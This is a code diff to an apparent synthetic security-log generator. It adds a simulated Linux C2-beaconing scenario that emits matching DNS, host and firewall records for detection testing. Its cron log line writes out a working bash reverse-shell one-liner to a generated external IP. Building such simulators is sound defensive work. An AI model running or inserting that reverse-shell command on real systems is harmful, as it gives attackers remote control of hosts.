@@ -127,6 +127,7 @@ _THREATS = [
     {"event": "wip_linux_ransomware_chain", "weight": 2},
     {"event": "wip_linux_fileless_implant", "weight": 2},
     {"event": "wip_linux_cred_theft_lateral", "weight": 2},
+    {"event": "wip_linux_c2_crossfeed", "weight": 2},
 ]
 
 
@@ -3154,6 +3155,37 @@ def _t_linux_cred_theft_lateral(config, ctx):
     return _multi([a, b], 30, 180)
 
 
+def _t_linux_c2_crossfeed(config, ctx):
+    """ATTACK PATH (cross-module) -- a compromised Linux host beaconing to C2, visible on three
+    feeds at once: it resolves the C2 domain (published to the DNS feed over the bus), runs a
+    reverse shell on the host (linux_linux_raw), and its outbound C2 sessions are logged by the
+    firewall (published to the network_flow bus). The shared host IP, C2 domain and external IP
+    tie the Linux, DNS and firewall records into one cross-module story."""
+    seq, user, src, pid, port, sid, tty = _human_session(config, ctx)
+    h = seq.host
+    try:
+        from modules import threat_domains as _td
+    except Exception:
+        try:
+            import threat_domains as _td
+        except Exception:
+            _td = None
+    dom = (_td.threat_domain() if _td else None) or f"c2-{random.randint(0, 0xffffff):06x}.top"
+    c2ip = rare_external_ip()
+    seq.hook(lambda ts: xfeed_publish("dns_c2_lookup", {"client_ip": h["ip"], "domain": dom}))
+    seq.gap(1, 5)
+    _cron_run(seq, f"/bin/bash -c 'bash -i >& /dev/tcp/{c2ip}/443 0>&1'", user=user)
+    _pub_ext_flow(seq, c2ip, 443, "ssl", random.randint(1000, 8000), random.randint(2000, 40000),
+                  random.randint(120, 1800))
+    seq.gap(30, 120)
+    for _ in range(random.randint(2, 4)):
+        _pub_ext_flow(seq, c2ip, 443, "ssl", random.randint(300, 1500), random.randint(300, 3000),
+                      random.randint(30, 120))
+        seq.gap(20, 90)
+    _ssh_close(seq, user, src, pid, port, sid)
+    return seq.lines()
+
+
 def _t_linux_killchain(config, ctx):
     """A full chain across feeds: an internet source brute-forces the exposed SFTP server,
     a partner account falls and its files are pulled, the credential is reused to pivot to
@@ -3252,6 +3284,7 @@ _THREAT_FUNCS = {
     "wip_linux_ransomware_chain": _t_linux_ransomware_chain,
     "wip_linux_fileless_implant": _t_linux_fileless_implant,
     "wip_linux_cred_theft_lateral": _t_linux_cred_theft_lateral,
+    "wip_linux_c2_crossfeed": _t_linux_c2_crossfeed,
 }
 
 
